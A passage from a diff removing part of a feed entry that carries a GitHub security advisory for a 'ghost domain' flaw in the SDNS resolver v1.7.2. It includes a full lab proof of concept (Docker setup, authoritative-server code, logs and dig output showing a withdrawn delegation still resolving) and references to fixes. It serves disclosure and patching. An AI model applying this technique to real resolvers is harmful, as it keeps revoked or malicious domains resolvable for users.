-</ul>
-<h2 id="sdns-configuration-used">SDNS configuration used</h2>
-<p>The exact SDNS config generated by the harness was:</p>
-<pre><code class="language-toml">version = "1.7.0"
-directory = "/artifacts/sdns-run"
-bind = "10.58.0.13:53"
-api = "127.0.0.1:9188"
-outboundips = ["10.58.0.13"]
-rootservers = ["10.58.0.10:53"]
-root6servers = []
-dnssec = "off"
-forwarderservers = []
-loglevel = "debug"
-querytimeout = "10s"
-timeout = "2s"
-expire = 600
-cachesize = 100000
-prefetch = 25
-qname_min_level = 0
-chaos = true
-tcpkeepalive = false
-reflexenabled = true
-reflexblockmode = false
-reflexlearningmode = true
-reflexthreshold = 1.0
-</code></pre>
-<p>Note: <code>version = "1.7.0"</code> is the configuration format field. The tested SDNS binary is <code>sdns v1.7.2</code>.</p>
-<h2 id="docker-environment">Docker environment</h2>
-<p>I reproduced this on Docker Desktop using Linux arm64 containers.</p>
-<p>Base images:</p>
-<pre><code class="language-text">golang:1.26-bookworm
-debian:bookworm-slim
-python:3.12-slim
-</code></pre>
-<p>The SDNS image was built from the <code>v1.7.2</code> source tarball:</p>
-<pre><code class="language-bash">curl -L \
-  -o sdns-v1.7.2.tar.gz \
-  https://api.github.com/repos/semihalev/sdns/tarball/refs/tags/v1.7.2
-</code></pre>
-<p>The relevant <code>Dockerfile.sdns</code> build logic was:</p>
-<pre><code class="language-dockerfile">FROM golang:1.26-bookworm AS build
-
-WORKDIR /src
-ADD sdns-v1.7.2.tar.gz /src/
-
-RUN set -eux; \
-    srcdir="$(find /src -mindepth 1 -maxdepth 1 -type d | head -n 1)"; \
-    cd "$srcdir"; \
-    CGO_ENABLED=0 go build -trimpath -ldflags="-s -w" -o /usr/local/bin/sdns .
-
-FROM debian:bookworm-slim
-
-ENV DEBIAN_FRONTEND=noninteractive \
-    PYTHONDONTWRITEBYTECODE=1 \
-    PYTHONUNBUFFERED=1
-
-RUN set -eux; \
-    apt-get update; \
-    apt-get install -y --no-install-recommends ca-certificates dnsutils python3; \
-    rm -rf /var/lib/apt/lists/*
-
-COPY --from=build /usr/local/bin/sdns /usr/local/bin/sdns
-
-WORKDIR /lab
-COPY reproduce_sdns_ghost.py /lab/reproduce_sdns_ghost.py
-
-ENTRYPOINT ["python3", "/lab/reproduce_sdns_ghost.py"]
-</code></pre>
-<p>The authoritative containers used Python and dnspython:</p>
-<pre><code class="language-dockerfile">FROM python:3.12-slim
-
-ENV PYTHONDONTWRITEBYTECODE=1 \
-    PYTHONUNBUFFERED=1
-
-WORKDIR /lab
-
-RUN pip install --no-cache-dir dnspython==2.6.1
-
-COPY auth_service.py /lab/auth_service.py
-
-ENTRYPOINT ["python3", "/lab/auth_service.py"]
-</code></pre>
-<p>The Docker Compose environment was:</p>
-<pre><code class="language-yaml">name: docker-sdns-latest-ghost
-
-services:
-  root:
-    build:
-      context: .
-      dockerfile: Dockerfile.auth
-    environment:
-      AUTH_ROLE: root
-      BIND_IP: 10.58.0.10
-      ROOT_IP: 10.58.0.10
-      PARENT_IP: 10.58.0.11
-      CHILD_IP: 10.58.0.12
-      PARENT_ZONE: ghostzone.
-      CHILD_LABEL: loop
-      WWW_LABEL: www
-      AUTH_PORT: 53
-    networks:
-      ghostnet:
-        ipv4_address: 10.58.0.10
-
-  parent:
-    build:
-      context: .
-      dockerfile: Dockerfile.auth
-    environment:
-      AUTH_ROLE: parent
-      BIND_IP: 10.58.0.11
-      ROOT_IP: 10.58.0.10
-      PARENT_IP: 10.58.0.11
-      CHILD_IP: 10.58.0.12
-      PARENT_ZONE: ghostzone.
-      CHILD_LABEL: loop
-      WWW_LABEL: www
-      AUTH_PORT: 53
-      WITHDRAW_AFTER: 5.0
-      PARENT_DELEGATION_TTL: 4
-    networks:
-      ghostnet:
-        ipv4_address: 10.58.0.11
-
-  child:
-    build:
-      context: .
-      dockerfile: Dockerfile.auth
-    environment:
-      AUTH_ROLE: child
-      BIND_IP: 10.58.0.12
-      ROOT_IP: 10.58.0.10
-      PARENT_IP: 10.58.0.11
-      CHILD_IP: 10.58.0.12
-      PARENT_ZONE: ghostzone.
-      CHILD_LABEL: loop
-      WWW_LABEL: www
-      AUTH_PORT: 53
-      CHILD_NS_TTL: 12
-      CHILD_A_TTL: 12
-      SEED_DELAY: 4.5
-      RENEW_EPSILON: 0.25
-      RENEW_WINDOW: 4.5
-    networks:
-      ghostnet:
-        ipv4_address: 10.58.0.12
-
-  repro:
-    build:
-      context: .
-      dockerfile: Dockerfile.sdns
-    depends_on:
-      root:
-        condition: service_started
-      parent:
-        condition: service_started
-      child:
-        condition: service_started
-    environment:
-      ARTIFACT_DIR: /artifacts
-      RECURSOR_IP: 10.58.0.13
-      ROOT_IP: 10.58.0.10
-      PARENT_IP: 10.58.0.11
-      CHILD_IP: 10.58.0.12
-      PARENT_ZONE: ghostzone.
-      CHILD_LABEL: loop
-      WWW_LABEL: www
-      RECURSOR_PORT: 53
-      AUTH_PORT: 53
-      API_ADDR: 127.0.0.1:9188
-      TRIGGER_TTL: 3
-      PREFETCH_PERCENT: 25
-      WITHDRAW_AFTER: 5.0
-      CHILD_NS_TTL: 12
-      CHILD_A_TTL: 12
-      SEED_DELAY: 4.5
-      RENEW_EPSILON: 0.25
-      RENEW_WINDOW: 4.5
-      REFRESH_GOAL: 1
-      GHOST_GOAL: 1
-      OBSERVE_SECONDS: 90
-    volumes:
-      - ./artifacts:/artifacts
-    networks:
-      ghostnet:
-        ipv4_address: 10.58.0.13
-
-networks:
-  ghostnet:
-    driver: bridge
-    ipam:
-      config:
-        - subnet: 10.58.0.0/24
-</code></pre>
-<h2 id="poc-behavior">PoC behavior</h2>
-<p>The authoritative server implements the following behavior:</p>
-<pre><code class="language-python"># parent authority behavior
-if qname.is_subdomain(LOOP_APEX):
-    arm_clock(f"parent received first loop-apex query for {qname}")
-    if now() &lt; WITHDRAW_AFTER:
-        # Before withdrawal: delegate loop.ghostzone. to the child.
-        add_authority(response, LOOP_APEX_TEXT, PARENT_DELEGATION_TTL, "NS", LOOP_NS_TEXT)
-        add_additional(response, LOOP_NS_TEXT, PARENT_DELEGATION_TTL, "A", CHILD_IP)
-        return response
-
-    # After withdrawal: parent returns NXDOMAIN for descendants.
-    return nxdomain_with_soa(query, TEST_APEX_TEXT, TEST_NS_TEXT, PARENT_HOSTMASTER)
-</code></pre>
-<pre><code class="language-python"># child authority behavior
-if qname == LOOP_APEX and qtype == dns.rdatatype.NS:
-    delay = maybe_delay_loop_ns()
-    if delay &gt; 0:
-        time.sleep(delay)
-
-    response = dns.message.make_response(query)
-    response.flags |= dns.flags.AA
-    add_answer(response, LOOP_APEX_TEXT, CHILD_NS_TTL, "NS", LOOP_NS_TEXT)
-    add_additional(response, LOOP_NS_TEXT, CHILD_NS_TTL, "A", CHILD_IP)
-    return response
-
-if qname == WWW_LOOP and qtype == dns.rdatatype.A:
-    response = dns.message.make_response(query)
-    response.flags |= dns.flags.AA
-    add_answer(response, WWW_LOOP_TEXT, CHILD_A_TTL, "A", "192.0.2.55")
-    return response
-</code></pre>
-<p>The reproduction script performs these actions:</p>
-<ol>
-<li>Starts SDNS with the config shown above.</li>
-<li>Seeds <code>loop.ghostzone. NS</code> through SDNS.</li>
-<li>Waits until the parent withdrawal has occurred.</li>
-<li>Repeatedly queries:<ul>
-<li>SDNS for <code>loop.ghostzone. NS</code></li>
-<li>SDNS for <code>www.loop.ghostzone. A</code></li>
-<li>the parent authority directly for <code>www.loop.ghostzone. A</code></li>
-</ul>
-</li>
-<li>Records a ghost event when:<ul>
-<li>SDNS has refreshed the <code>loop.ghostzone. NS</code> TTL upward again,</li>
-<li>the parent returns <code>NXDOMAIN</code>,</li>
-<li>SDNS still returns <code>NOERROR</code> for the descendant <code>A</code> record,</li>
-<li>the event occurs after the original seed lease should have expired.</li>
-</ul>
-</li>
-</ol>
-<p>The run command was:</p>
-<pre><code class="language-bash">REFRESH_GOAL=1 \
-GHOST_GOAL=1 \
-OBSERVE_SECONDS=90 \
-docker compose up --build --abort-on-container-exit --exit-code-from repro
-</code></pre>
-<h2 id="current-behavior">Current behavior</h2>
-<p>The run succeeded with:</p>
-<pre><code class="language-text">[result] SUCCESS: reproduced ghost domain on SDNS
-</code></pre>
-<p>A compressed timeline from the Docker logs:</p>
-<pre><code class="language-text">parent-1  | [parent   0.000] udp &lt;- 10.58.0.13:48404 q=loop.ghostzone./NS
-parent-1  | [parent   0.000] timer armed: parent received first loop-apex query for loop.ghostzone.
-child-1   | [child    0.000] udp &lt;- 10.58.0.13:39788 q=loop.ghostzone./NS
-child-1   | [child    0.000] timer armed: child received first loop-apex query for loop.ghostzone.
-child-1   | [child    4.506] udp &lt;- 10.58.0.13:43303 q=loop.ghostzone./NS
-repro-1   | [seed] status=NOERROR ttl=12
-</code></pre>
-<p>After the parent withdrawal timer:</p>
-<pre><code class="language-text">parent-1  | [parent   5.087] udp &lt;- 10.58.0.13:43152 q=www.loop.ghostzone./A
-repro-1   | [obs 001.0s] ns=NOERROR/10 parent=NXDOMAIN recurA=NOERROR/11
-</code></pre>
-<p>Then, when SDNS refreshes the <code>loop.ghostzone. NS</code> RRset, the refresh goes to the child:</p>
-<pre><code class="language-text">child-1   | [child   12.347] udp &lt;- 10.58.0.13:36007 q=loop.ghostzone./NS
-child-1   | [child   16.351] tcp &lt;- 10.58.0.13:40449 q=loop.ghostzone./NS
-repro-1   | [refresh 1] ttl jump to 12 at 12.2s
-repro-1   | [obs 012.2s] ns=NOERROR/12 parent=NXDOMAIN recurA=NOERROR/0
-child-1   | [child   16.758] udp &lt;- 10.58.0.13:53065 q=loop.ghostzone./NS
-child-1   | [child   16.758] udp &lt;- 10.58.0.13:35150 q=www.loop.ghostzone./A
-repro-1   | [obs 012.9s] ns=NOERROR/11 parent=NXDOMAIN recurA=NOERROR/11
-</code></pre>
-<p>A later cycle produced the recorded ghost event:</p>
-<pre><code class="language-text">child-1   | [child   24.784] udp &lt;- 10.58.0.13:57265 q=loop.ghostzone./NS
-child-1   | [child   28.789] tcp &lt;- 10.58.0.13:37471 q=loop.ghostzone./NS
-child-1   | [child   28.806] tcp &lt;- 10.58.0.13:51059 q=www.loop.ghostzone./A
-parent-1  | [parent  28.824] udp &lt;- 10.58.0.13:34394 q=www.loop.ghostzone./A
-repro-1   | [refresh 2] ttl jump to 12 at 24.7s
-repro-1   | [ghost 1] parent=NXDOMAIN while recursive A=NOERROR at 24.7s after refresh 2
-repro-1   | [obs 024.7s] ns=NOERROR/12 parent=NXDOMAIN recurA=NOERROR/12
-</code></pre>
-<p>The SDNS debug log shows the prefetch path using the cached <code>loop.ghostzone.</code> nameserver information and sending upstream traffic to the former child <code>10.58.0.12:53</code>:</p>
-<pre><code class="language-text">DEBUG Processing prefetch                     query="loop.ghostzone. NS IN"
-DEBUG Nameserver cache hit                    query="loop.ghostzone. IN NS" cd=true
-DEBUG Query inserted                          zone=loop.ghostzone. query="loop.ghostzone. IN NS"
-DEBUG Exchange failed for upstream server     query="loop.ghostzone. IN NS" upstream=10.58.0.12:53 net=udp
-DEBUG Query inserted                          zone=loop.ghostzone. query="loop.ghostzone. IN NS"
-DEBUG Exchange failed for upstream server     query="loop.ghostzone. IN NS" upstream=10.58.0.12:53 net=udp
-DEBUG Prefetch stored in cache                query="loop.ghostzone. NS IN" answers=1 minTTL=12
-</code></pre>
-<p>The UDP "failed" lines above are expected in this PoC because the child intentionally delays selected responses; SDNS retries and eventually stores the child response in cache.</p>
-<p>The important point is the selected upstream: <code>10.58.0.12:53</code>, the former child authority. The parent authority is <code>10.58.0.11:53</code>.</p>
-<h2 id="direct-parent-vs-recursive-proof">Direct parent-vs-recursive proof</h2>
-<p>At the end of the run, the parent authority directly returned <code>NXDOMAIN</code>:</p>
-<pre><code class="language-text">; &lt;&lt;&gt;&gt; DiG 9.18.49-1~deb12u1-Debian &lt;&lt;&gt;&gt; @10.58.0.11 -p 53 www.loop.ghostzone. A +norecurse +time=2 +tries=1
-;; -&gt;&gt;HEADER&lt;&lt;- opcode: QUERY, status: NXDOMAIN, id: 6155
-;; flags: qr aa; QUERY: 1, ANSWER: 0, AUTHORITY: 1, ADDITIONAL: 1
-
-;; QUESTION SECTION:
-;www.loop.ghostzone.        IN  A
-
-;; AUTHORITY SECTION:
-ghostzone.        30  IN  SOA ns.ghostzone. hostmaster.ghostzone. 1 30 30 30 30
-</code></pre>
-<p>But SDNS still returned a positive descendant answer:</p>
-<pre><code class="language-text">; &lt;&lt;&gt;&gt; DiG 9.18.49-1~deb12u1-Debian &lt;&lt;&gt;&gt; @10.58.0.13 -p 53 www.loop.ghostzone. A +time=2 +tries=1
-;; -&gt;&gt;HEADER&lt;&lt;- opcode: QUERY, status: NOERROR, id: 38388
-;; flags: qr rd ra; QUERY: 1, ANSWER: 1, AUTHORITY: 0, ADDITIONAL: 1
-
-;; QUESTION SECTION:
-;www.loop.ghostzone.        IN  A
-
-;; ANSWER SECTION:
-www.loop.ghostzone.  12  IN  A  192.0.2.55
-</code></pre>
-<p>SDNS also still returned a refreshed child-side <code>NS</code> RRset:</p>
-<pre><code class="language-text">; &lt;&lt;&gt;&gt; DiG 9.18.49-1~deb12u1-Debian &lt;&lt;&gt;&gt; @10.58.0.13 -p 53 loop.ghostzone. NS +time=2 +tries=1
-;; -&gt;&gt;HEADER&lt;&lt;- opcode: QUERY, status: NOERROR, id: 62458
-;; flags: qr rd ra; QUERY: 1, ANSWER: 1, AUTHORITY: 0, ADDITIONAL: 1
-
-;; QUESTION SECTION:
-;loop.ghostzone.            IN  NS
-
-;; ANSWER SECTION:
-loop.ghostzone.      12  IN  NS ns.loop.ghostzone.
-</code></pre>
-<h2 id="expected-behavior">Expected behavior</h2>
-<p>When refreshing a cached delegation, SDNS should not allow a removed child delegation to be renewed solely from the former child authority.</p>
-<p>At minimum, once the parent has withdrawn the delegation and returns <code>NXDOMAIN</code> for descendants, SDNS should not continue returning positive answers below that removed child due to prefetch refresh from the former child.</p>
-<p>A safer refresh behavior would be to revalidate the delegation through the parent side before storing or extending the child-side <code>NS</code> RRset.</p>
-<h2 id="why-the-refresh-goes-to-the-child-not-the-parent">Why the refresh goes to the child, not the parent</h2>
-<p>The parent receives the initial <code>loop.ghostzone./NS</code> query before withdrawal:</p>
-<pre><code class="language-text">parent-1 | [parent 0.000] udp &lt;- 10.58.0.13:48404 q=loop.ghostzone./NS
-</code></pre>
-<p>After withdrawal, the parent log shows only the harness's direct parent checks for <code>www.loop.ghostzone./A</code>, all producing <code>NXDOMAIN</code> in the observation output.</p>
-<p>The later <code>loop.ghostzone./NS</code> refresh traffic appears on the child:</p>
-<pre><code class="language-text">child-1 | [child 12.347] udp &lt;- 10.58.0.13:36007 q=loop.ghostzone./NS
-child-1 | [child 16.351] tcp &lt;- 10.58.0.13:40449 q=loop.ghostzone./NS
-child-1 | [child 24.784] udp &lt;- 10.58.0.13:57265 q=loop.ghostzone./NS
-child-1 | [child 28.789] tcp &lt;- 10.58.0.13:37471 q=loop.ghostzone./NS
-</code></pre>
-<p>SDNS's own debug log agrees:</p>
-<pre><code class="language-text">Processing prefetch query="loop.ghostzone. NS IN"
-Nameserver cache hit query="loop.ghostzone. IN NS"
-Exchange failed for upstream server query="loop.ghostzone. IN NS" upstream=10.58.0.12:53
-Prefetch stored in cache query="loop.ghostzone. NS IN" answers=1 minTTL=12
-</code></pre>
-<p>So the reproduced behavior is specifically: after the parent-side delegation is no longer valid, SDNS continues to refresh from the former child.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/semihalev/sdns/security/advisories/GHSA-mqfw-f48p-2vc8">https://github.com/semihalev/sdns/security/advisories/GHSA-mqfw-f48p-2vc8</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-85997">https://nvd.nist.gov/vuln/detail/CVE-2026-85997</a></li>
-<li><a href="https://github.com/semihalev/sdns/pull/513">https://github.com/semihalev/sdns/pull/513</a></li>
-<li><a href="https://github.com/semihalev/sdns/pull/514">https://github.com/semihalev/sdns/pull/514</a></li>
-<li><a href="https://github.com/semihalev/sdns/pull/515">https://github.com/semihalev/sdns/pull/515</a></li>
-<li><a href="https://github.com/semihalev/sdns/commit/39825c74fbbc978d626fff340c949d1dcd7c7e16">https://github.com/semihalev/sdns/commit/39825c74fbbc978d626fff340c949d1dcd7c7e16</a></li>
-<li><a href="https://github.com/semihalev/sdns/commit/a799a5972c5f3a6696554192e1664846b16d9bc9">https://github.com/semihalev/sdns/commit/a799a5972c5f3a6696554192e1664846b16d9bc9</a></li>
-<li><a href="https://github.com/semihalev/sdns/commit/f0e26da59a8f65d25170706792016b9c771a1a51">https://github.com/semihalev/sdns/commit/f0e26da59a8f65d25170706792016b9c771a1a51</a></li>
-<li><a href="https://github.com/semihalev/sdns/releases/tag/v1.7.3">https://github.com/semihalev/sdns/releases/tag/v1.7.3</a></li>
-<li><a href="https://github.com/advisories/GHSA-mqfw-f48p-2vc8">https://github.com/advisories/GHSA-mqfw-f48p-2vc8</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-mqfw-f48p-2vc8</uri>
-        </author>
-        <category label="severity" term="HIGH"/>
-        <published>2026-12-11T17:54:42.000Z</published>
     </entry>
 </feed>
